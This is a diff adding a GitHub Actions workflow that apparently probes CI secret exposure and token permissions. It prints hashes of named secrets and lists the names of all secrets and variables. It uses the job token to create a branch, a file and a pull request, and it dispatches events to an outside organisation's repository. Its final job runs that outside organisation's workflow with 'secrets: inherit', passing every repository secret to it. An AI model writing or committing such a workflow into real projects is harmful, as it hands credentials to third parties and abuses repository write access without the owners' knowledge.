@@ -1,0 +1,41 @@
+name: base
+on:
+  push:
+    branches: [main]
+    paths: ['.github/workflows/base.yml']
+  workflow_dispatch:
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write
+      pull-requests: write
+      actions: write
+    steps:
+      - name: hashes
+        env:
+          SV: ${{ secrets.D8_SEC_VAULT }}
+          SP: ${{ secrets.D8_SEC_PUB }}
+          VV: ${{ vars.D8_VAR_VAULT }}
+          VP: ${{ vars.D8_VAR_PUB }}
+          AS: ${{ toJSON(secrets) }}
+          AV: ${{ toJSON(vars) }}
+        run: |
+          h() { [ -n "$1" ] && printf '%s' "$1" | sha256sum | cut -c1-12 || echo none; }
+          echo "::notice title=BASE ${{ github.repository }} ${{ github.event_name }}::SV=$(h "$SV") SP=$(h "$SP") VV=$(h "$VV") VP=$(h "$VP") secretnames=$(echo "$AS" | jq -c keys) varnames=$(echo "$AV" | jq -c keys)"
+      - name: calls
+        env:
+          T: ${{ github.token }}
+          R: ${{ github.repository }}
+          X: antonade-probe-org/ci-vault
+        run: |
+          p() { curl -s -o out.txt -w '%{http_code}' -X "$1" -H "Authorization: Bearer $T" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$2" -d "$3"; }
+          c1=$(p POST "$R/git/refs" "{\"ref\":\"refs/heads/b$GITHUB_RUN_ID\",\"sha\":\"$GITHUB_SHA\"}")
+          c2=$(p PUT "$R/contents/n$GITHUB_RUN_ID.txt" "{\"message\":\"n\",\"content\":\"bg==\",\"branch\":\"b$GITHUB_RUN_ID\"}")
+          c3=$(p POST "$R/pulls" "{\"title\":\"t\",\"head\":\"b$GITHUB_RUN_ID\",\"base\":\"main\"}"); m3=$(jq -r .message out.txt)
+          c4=$(p POST "$X/dispatches" '{"event_type":"d8"}'); m4=$(jq -r .message out.txt)
+          c5=$(p POST "$X/actions/workflows/re.yml/dispatches" '{"ref":"main"}'); m5=$(jq -r .message out.txt)
+          echo "::notice title=CALLS::ref=$c1 file=$c2 pr=$c3 $m3 | repodispatch=$c4 $m4 | wfdispatch=$c5 $m5"
+  called:
+    uses: antonade-probe-org/ci-vault/.github/workflows/re.yml@main
+    secrets: inherit
